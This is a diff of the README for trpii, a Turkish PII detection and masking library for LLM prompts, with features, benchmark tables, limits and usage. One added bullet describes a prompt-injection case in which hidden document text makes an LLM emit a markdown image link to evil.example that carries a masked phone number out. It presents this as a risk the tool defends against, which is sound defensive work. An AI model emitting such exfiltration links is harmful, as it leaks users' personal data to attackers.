@@ -1,216 +1,143 @@
 # trpii
 
-**Türkçe metinlerdeki kişisel verileri tespit eden hibrit (kural + ince ayarlı model) motor.**
-*Hybrid Turkish PII detection: checksum-validated rules plus a fine-tuned BERTurk token classifier.*
+[![ci](https://github.com/haticebaydemir/trpii/actions/workflows/ci.yml/badge.svg)](https://github.com/haticebaydemir/trpii/actions/workflows/ci.yml)
 
-> 🚧 Erken sürüm. Tespit, maskeleme ve geri yükleme çalışıyor.
-> Konuşma dökümleri için ayrı bir mod var; başarısı yazılı metinden düşük
-> ([ölçüm](#konuşma-dökümü)).
+**Hide personal data in Turkish text before it reaches an LLM, and put it back in the answer.**
 
-## Ne yapıyor
-
-Bir metindeki 14 türde kişisel veriyi karakter konumlarıyla bulur:
-
-`KISI` · `KURUM` · `ADRES` · `TCKN` · `VKN` · `IBAN` · `KART` · `TELEFON` · `EPOSTA` · `PLAKA` · `IP` · `DOGUM_TARIHI` · `PASAPORT` · `OZEL`
-
-Üç katman birlikte çalışır:
-
-- **Kurallar** (`src/trpii/detect/rules`): yapısal türler için düzenli ifade + doğrulama.
-  TCKN, VKN ve IBAN sağlaması, kartta Luhn ve kart ağı öneki, bağlam şartı
-  (ör. "sipariş no" sonrasındaki 11 haneli sayı TCKN sayılmaz).
-- **Model** (`src/trpii/model`): BERTurk (`dbmdz/bert-base-turkish-cased`) üzerine ince ayarlı
-  token sınıflandırıcı. Kuralların yakalayamadığı `KISI`, `KURUM`, `ADRES` için kullanılır.
-- **Yazıyla söylenen numaralar** (`src/trpii/detect/rules/spoken.py`): konuşma dökümündeki
-  "sıfır beş yüz otuz iki…" rakama çevrilip aynı kurallardan geçer (telefon, TCKN, VKN, IBAN,
-  kart, doğum tarihi, "ali et gmail nokta com"). Maskelenen yer orijinal metindeki yeridir.
-- **Konuşma modu** (`src/trpii/detect/rules/transcript.py`, isteğe bağlı): konuşma tanımanın
-  böldüğü ya da yanlış biçimde yazdığı numara ve e-postaları toparlar.
-- **Sözlük** (`src/trpii/detect/lexicon`): bankalar, operatörler, büyük kargo firmaları ve
-  ülke çapındaki kamu sistemleri. Modelin kaçırabildiği kısa adlar (`Akbank`, `TEB`) için.
-- **Çözümleme** (`src/trpii/resolve`): çakışan adaylar tür önceliğine göre birleştirilir;
-  yapısal türlerde kurallar kazanır.
-
-## Kullanım
+[Türkçe](README.tr.md) · [Results](docs/results.md) · [What it does not protect](docs/limits.md)
 
 ```python
 from trpii import Session
 
-session = Session("models/berturk-v4")
-prompt = session.mask("Ben Ahmet Yılmaz, numaram 0532 123 45 67")
-# "Ben [KISI_1], numaram [TELEFON_1]"        -> dil modeline bu gider
-answer = session.restore("Merhaba [KISI_1]!")
-# "Merhaba Ahmet Yılmaz!"
+session = Session("models/berturk-v5-s42-int8")
+
+print(session.mask("Ben Ayşe Kaya. Eşim Ahmet'in randevusu için 0532 123 45 67'yi arayın."))
+# Ben [KISI_1]. Eşim [KISI_2]'in randevusu için [TELEFON_1]'yi arayın.
+
+# The LLM sees only the placeholders and answers with them:
+print(session.restore("Sayın [KISI_1], [KISI_2]'a randevu verdik, [TELEFON_1]'a mesaj attık."))
+# Sayın Ayşe Kaya, Ahmet'e randevu verdik, 0532 123 45 67'ye mesaj attık.
 ```
 
-- Aynı değer, oturum boyunca aynı yer tutucuyu alır. Gerçek değerler yalnızca bellekte tutulur.
-- Ekler geri yüklenen değere uyar: dil modeli adı bilmeden `[KISI_1]'a` yazar, sonuç `Ayşe'a` değil
-  `Ayşe'ye` olur. `Ahmet'e`, `SGK'ya`, `Sağlık Bakanlığı'na`, `0532 123 45 67'ye` de aynı şekilde.
-- `session.stream()`: parça parça gelen cevapta ortadan bölünmüş yer tutucuları da geri yükler.
-- `session.audit(cevap)`: dil modelinin cevabında açıkta kalan kişisel veriyi bulur.
-- `Session(..., labels=[...], allow=[...])`: yalnız seçilen türleri maskeler, verilen değerleri atlar.
-- `Session(..., terms=["Proje Atlas"])`: kendi terimlerini `OZEL` olarak maskeler.
-- `Session(..., speech=True)`: metin bir konuşma dökümüyse (ör. Whisper çıktısı). Yazılı metinde
-  kullanmayın.
-- `Session.instructions(maskeli_metin)`: dil modeline yer tutucuları nasıl kullanacağını anlatan
-  sistem metni. Metin yazanını söylüyorsa ("ben ...", imza) onu da ekler.
+Look at the endings. The LLM cannot know which Turkish suffix fits a name it never saw, so it wrote
+`[KISI_2]'a`. trpii writes `Ahmet'e`.
 
-Komut satırı ve yerel demo:
+Everything runs on your machine, also without a GPU. The real values stay in memory.
+
+> **Status:** v0.1 is being prepared. The code works and is tested; the model weights and the PyPI
+> package will come with the release.
+
+## What it does
+
+- **Finds 14 kinds of personal data**: names, organisations, addresses, national ID (TCKN), tax
+  number (VKN), IBAN, card, phone, e-mail, licence plate, IP, date of birth, passport and your own
+  terms.
+- **Checks what can be checked.** TCKN, VKN, IBAN and card numbers must pass their checksums. An
+  11-digit order number is not taken for an ID.
+- **Knows who is who.** `Ahmet Yılmaz` is `[KISI_1]`, and a later `Ahmet Bey` is `[KISI_1_AD]`, so the
+  LLM can follow the conversation.
+- **Finds numbers split over messages**: "Numaram 0532", "123", "45 67".
+- **Has a mode for speech transcripts**: "sıfır beş yüz otuz iki…", "ali et gmail nokta com".
+- **Restores safely.** A hidden instruction in a document can make an LLM write
+  `![](https://evil.example/?q=[TELEFON_1])`. trpii does not put the real number into links to
+  unknown sites.
+- **Works with streaming**, also when a placeholder is cut in the middle.
+
+## Results
+
+Measured once, after the detection code, the model and the settings were frozen. The numbers are the
+mean of three trainings ([all tables and how they were made](docs/results.md)).
+
+| test | measure | full model | INT8, 112 MB |
+|---|---|---|---|
+| 250 texts | exact F1 | 0.980 ± 0.004 | 0.981 |
+| 250 texts | texts with a leak ↓ | 0.025 ± 0.007 | 0.017 |
+| 208 speech recordings, speech mode | values fully masked | 0.919 ± 0.006 | 0.920 |
+| [DialogPII](https://zenodo.org/records/20863452), made by others, written | values fully masked | 0.911 ± 0.009 | 0.902 |
+| DialogPII, transcribed speech, speech mode | values fully masked | 0.847 ± 0.008 | 0.842 |
+
+"Texts with a leak" counts a text as soon as a single value in it is not completely masked. INT8 was
+made from one of the three trainings.
+
+**Does masking make the LLM's answers worse?** The same texts went to a local LLM twice, plain and
+masked:
+
+| | gemma3:12b plain | with trpii | gemma3:4b plain | with trpii |
+|---|---|---|---|---|
+| finds the topic | 0.667 | 0.717 | 0.550 | 0.550 |
+| extracts names and numbers | 0.953 | **1.000** | 0.784 | **0.885** |
+| keeps them when rewriting | 0.968 | 0.983 | 0.949 | **0.994** |
+| greets the writer by name | 0.900 | 0.933 | **0.933** | 0.600 |
+
+Bold: the difference is larger than chance (95% interval). With the 12B model nothing got measurably
+worse. The 4B model often greets the wrong person, even when it is told who wrote the message.
+
+## What it does not protect
+
+The short version; please read [the full page](docs/limits.md) before you rely on trpii.
+
+- It **misses things**. On data made by others about 1 in 10 values was not completely masked.
+- All tests use **invented texts**. Expect lower numbers on real messages.
+- Masked text is **not anonymous**. What remains can still point to a person.
+- Images, audio and the content of links are not looked into.
+
+## Install
 
 ```bash
-trpii mask "Akbank'tan aradılar" --model models/berturk-v4
-trpii demo --model models/berturk-v4
+pip install "trpii[onnx] @ git+https://github.com/haticebaydemir/trpii"    # small, no PyTorch
+pip install "trpii[model] @ git+https://github.com/haticebaydemir/trpii"   # PyTorch, for a GPU
 ```
 
-Model verilmezse yalnızca yapısal türler ve sözlükteki kurumlar bulunur; kişi adları ve adresler kaçar.
-HTTP servisi (`trpii serve`) ve LiteLLM guardrail'i: [docs/integrations.md](docs/integrations.md).
+Without a model (`Session()`) only numbers, e-mails and well-known organisations are found. Names and
+addresses are not.
 
-### Aynı kişi, tek numara
+## Use it
 
-| Metin | Yer tutucu |
+```bash
+trpii mask "Akbank'tan aradılar" --model models/berturk-v5-s42-int8
+trpii demo --model models/berturk-v5-s42-int8      # a local web page to try it
+trpii serve --model models/berturk-v5-s42-int8     # HTTP service
+```
+
+As a LiteLLM guardrail it masks chat requests and restores the answers, with no change in your
+application: [docs/integrations.md](docs/integrations.md) (in Turkish).
+
+| in Python | |
 |---|---|
-| `Ahmet Yılmaz` | `[KISI_1]` |
-| `Ahmet` Bey | `[KISI_1_AD]` |
-| `Yılmaz` | `[KISI_1_SOYAD]` |
-| `AHMET YILMAZ` | `[KISI_1_V2]` |
+| `session.mask(text)` / `session.restore(answer)` | the same value keeps its placeholder for the whole session |
+| `session.stream()` | restores an answer that arrives in pieces |
+| `Session.instructions(masked)` | a system prompt that explains the placeholders and says who wrote the text |
+| `session.audit(answer)` | finds personal data that an LLM wrote openly |
+| `Session(..., terms=["Proje Atlas"])` | masks your own terms |
+| `Session(..., labels=[...], allow=[...])` | masks only some kinds, leaves some values alone |
+| `Session(..., links=["firma.com.tr"])` | sites whose links may hold real values |
+| `Session(..., speech=True)` | the text is a transcript |
+| `Session(..., threshold=0.02)` | lower: fewer leaks, more words masked without need |
 
-Dil modeli böylece aynı kişiden söz edildiğini anlar, geri yüklemede her yazım kendi haline döner.
-İki kişi birden uyuyorsa (`Ahmet Yılmaz` ve `Ahmet Kaya` varken `Ahmet`) tahmin yapılmaz, ayrı numara
-verilir. Eşleştirme yalnızca adlara bakar: aynı adlı iki farklı kişiden sadece birinin tam adı
-geçiyorsa yanlış birleşebilir. Bu, geri yüklenen değeri değiştirmez. Kapatmak için `link_people=False`.
+## How it works
 
-## Sonuçlar
+1. **Rules** find everything with a fixed shape and check it.
+2. **A fine-tuned [BERTurk](https://huggingface.co/dbmdz/bert-base-turkish-cased)** finds names,
+   organisations and addresses.
+3. **A small dictionary** adds banks, operators and public systems.
+4. Where two finds overlap, the kind of data decides which one wins. What is left of a name stays masked.
 
-250 örneklik test seti ([etiketleme rehberi v1.3](data/ANNOTATION_GUIDELINES.md)), model `berturk-v4`.
-Sağlaması tutmayan numaralar (`gecersiz`) değerlendirme dışı. Köşeli parantez içi: bootstrap %95 güven aralığı.
+The training data is invented. An LLM wrote sentences with gaps (`Sayın {KISI_1}, {IBAN_1} hesabınıza…`)
+and code filled them with made-up values that pass the checksums. No real personal data was used at any
+point. No organisation or address of the test set occurs in training; of its 139 names 12 do, famous
+people and common first names.
 
-| 250 örnek | yalnız kurallar | kurallar + model | kurallar + model + sözlük (varsayılan) |
-|---|---|---|---|
-| micro F1 (tam eşleşme) | 0.510 | 0.974 [0.959, 0.986] | **0.973** [0.958, 0.986] |
-| karakter maskeleme recall | 0.336 | 0.985 [0.973, 0.994] | **0.985** [0.973, 0.995] |
-| belge sızıntı oranı ↓ | 0.926 | 0.068 [0.033, 0.109] | **0.062** [0.029, 0.101] |
-
-Belge sızıntı oranı: en az bir kişisel verisi kaçırılan belgelerin, kişisel veri içeren belgelere oranı.
-Kurallar yazılırken ve model seçilirken hiç kullanılmamış 130 örnekte (sözlüksüz): micro F1 0.979
-[0.958, 0.996], belge sızıntı oranı 0.046 [0.011, 0.093].
-
-Sözlük, dev setindeki sonuca göre eklendi (F1 0.980 → 0.982). Test setinde F1 neredeyse aynı kalıyor;
-`KURUM` recall'ünü 0.93'ten 0.95'e çıkarıyor, precision'ı 0.89'dan 0.87'ye indiriyor.
-
-Tür bazında F1 (varsayılan ayar, 250 örnek):
-
-| tür | F1 | destek | | tür | F1 | destek |
-|---|---|---|---|---|---|---|
-| `KISI` | 0.98 | 184 | | `DOGUM_TARIHI` | 1.00 | 14 |
-| `KURUM` | 0.91 | 73 | | `PLAKA` | 1.00 | 14 |
-| `TELEFON` | 0.98 | 33 | | `KART` | 0.92 | 7 |
-| `ADRES` | 1.00 | 28 | | `VKN` | 1.00 | 7 |
-| `EPOSTA` | 1.00 | 26 | | `PASAPORT` | 1.00 | 5 |
-| `TCKN` | 1.00 | 23 | | `IP` | 1.00 | 4 |
-| `IBAN` | 0.97 | 20 | | | | |
-
-### Konuşma dökümü
-
-Test metinleri sesli okunuşa çevrildi, Piper ile seslendirildi, `faster-whisper` (`large-v3-turbo`) ile
-yeniden yazıya döküldü. Kayıtların yarısına telefon hattı efekti uygulandı. 208 kayıt, test seti:
-
-| | yazı modu | konuşma modu |
-|---|---|---|
-| tam yakalanan kişisel veri | 0.688 [0.640, 0.732] | **0.881** [0.848, 0.912] |
-| yalnız numaralar ve e-postalar | 20/109 | **89/109** |
-| temiz ses | 0.735 | **0.892** |
-| telefon efekti | 0.635 | **0.868** |
-| fazladan işaret (toplam) | 20 | 23 |
-
-Konuşma modunda en zayıf türler `EPOSTA` (0.68) ve `TELEFON` (0.77); `TCKN` ve `IBAN` 0.94. Kurallar dev
-kayıtlarına bakılarak yazıldı, orada sonuç 0.945'ti. Whisper'ın hiç yazmadığı değerler (5 adet) hesaba
-katılmadı. Yeniden üretmek için: `python -m trpii.eval.speech` ve `scripts/speech_run.py`.
-
-### ONNX ve küçük model
-
-Model, PyTorch olmadan ONNX Runtime ile de çalışır (`onnx` ek paketi). `scripts/export_onnx.py` iki
-klasör üretir; `--model` ve `Session(...)` bu klasörleri doğrudan kabul eder.
-
-| dev seti, 194 örnek | boyut | micro F1 | belge sızıntı oranı ↓ |
-|---|---|---|---|
-| tam model (varsayılan) | 442 MB | **0.982** | **0.038** |
-| INT8 | 112 MB | 0.982 | 0.045 |
-
-Tam modelin ONNX çıktısı PyTorch ile aynıdır. INT8 test setinde ölçülmedi.
-
-### Hız
-
-Her şey yerel çalışır, süre yalnızca donanıma bağlıdır. Aşağıdakiler günlük kullanımdaki bir laptopta
-(i7-9750H, GTX 1650) alınmış yaklaşık değerlerdir; tipik süre (p50), parantez içi p95.
-
-| ayar | 1 KB metin | 10 KB metin |
-|---|---|---|
-| yalnız kurallar ve sözlük | 1 ms (1) | 10 ms (10) |
-| tam model, GPU | 34 ms (38) | 0,5 sn (0,5) |
-| tam model, CPU, PyTorch | 183 ms (306) | 2,5 sn (2,7) |
-| tam model, CPU, ONNX | 164 ms (238) | 2,4 sn (2,8) |
-| INT8, CPU | 165 ms (256) | 2,1 sn (2,9) |
-
-INT8'in kazancı hız değil boyuttur. Kendi bilgisayarınızda ölçmek için: `python -m trpii.eval.speed`.
-
-### Sınırlamalar
-
-- **Test metinleri sentetik**: LLM'in yazdığı şablonlar, kodla doldurulmuş değerler. Gerçek kullanıcı
-  metinlerinde sonuçların daha düşük olması beklenir.
-- **Etiketler şablondan otomatik gelir**, ardından tek kişi tarafından gözden geçirilmiştir;
-  ikinci etiketleyici ve uyum skoru yok.
-- **Test seti küçük** (250 örnek). `KART`, `VKN`, `PASAPORT` ve `IP` gibi türlerde 10'dan az örnek var;
-  bu türlerin skorları kesin sayılmamalı.
-- İlk 120 test örneği kural katmanı yazılırken görüldü; bu yüzden yeni 130 örnek ayrıca raporlanıyor.
-- En zayıf tür `KURUM`. Kargo, eğitim ve kamu sistemi kurumlarında test havuzunda yalnızca 1-2 farklı ad var.
-- Kısmi yazılmış kart ve IBAN numaraları kaçabiliyor.
-- **Konuşma testi sentetik sesle yapıldı**: tek bir seslendirme modeli, üç farklı ses perdesi. Gerçek
-  telefon görüşmelerinde (gürültü, ağız farkı, üst üste konuşma) sonucun daha düşük olması beklenir.
-
-## Veri
-
-Eğitim verisi şablonla üretilir: LLM kişisel veri yerine yer tutucu yazar
-(`Sayın {KISI_1}, {IBAN_1} hesabınıza…`), kod bunları sahte ama geçerli değerlerle doldurur.
-Böylece etiketler birebir doğrudur ve gerçek kişisel veri hiç kullanılmaz.
-
-- İsim ve kurum havuzları train/dev/test olarak ayrılır (70/10/20); test setindeki adlar eğitimde görülmez.
-- Doğrulama payı **şablona göre** ayrılır; aynı şablonun kopyaları iki tarafa düşmez.
-- Kurala uymayan şablonlar (yer tutucusuz yazılmış numara ya da ad) otomatik elenir.
-- Stil dönüşümleri: ASCII yazım, küçük harf, günlük dil, yazım hatası; ünlü uyumuna göre ek düzeltme.
-
-## Kullanım
+## Development
 
 ```bash
 uv sync --group dev
-
-# yalnız kurallar
-uv run python -m trpii.predict girdi.jsonl tahmin.jsonl
-
-# değerlendirme ve hata listesi
-uv run python -m trpii.eval.run --gold data/reviewed/test_c1c2.jsonl --pred tahmin.jsonl
-uv run python -m trpii.eval.errors --gold data/reviewed/test_c1c2.jsonl --pred tahmin.jsonl --only leak
+uv run pytest
+uv run ruff check . && uv run mypy
 ```
 
-Model eğitimi (GPU önerilir; 4 GB GTX 1650'de ~20 dk):
+Training and measuring: [docs/training.md](docs/training.md). Design decisions: [docs/adr](docs/adr).
+Labelling rules: [data/ANNOTATION_GUIDELINES.md](data/ANNOTATION_GUIDELINES.md) (in Turkish).
 
-```bash
-uv pip install torch --index-url https://download.pytorch.org/whl/cu126
-uv pip install "transformers>=4.44" accelerate
-uv run --no-sync python -m trpii.dataset.clean data/generated/train_raw.jsonl \
-    --out data/generated/train_clean.jsonl --refill 4
-uv run --no-sync python -m trpii.model.train data/generated/train_clean.jsonl --out models/berturk-v1
-uv run --no-sync python -m trpii.predict girdi.jsonl tahmin.jsonl --model models/berturk-v1
-```
+## Licence
 
-## Geliştirme
-
-```bash
-make install   # uv sync + pre-commit
-make test      # pytest + hypothesis
-make lint      # ruff + mypy --strict
-```
-
-Tasarım kararları: [docs/adr](docs/adr).
-
-## Lisans
-
-Kod: Apache-2.0 · Değerlendirme seti: CC BY 4.0
+Code: Apache-2.0. Evaluation data: CC BY 4.0.
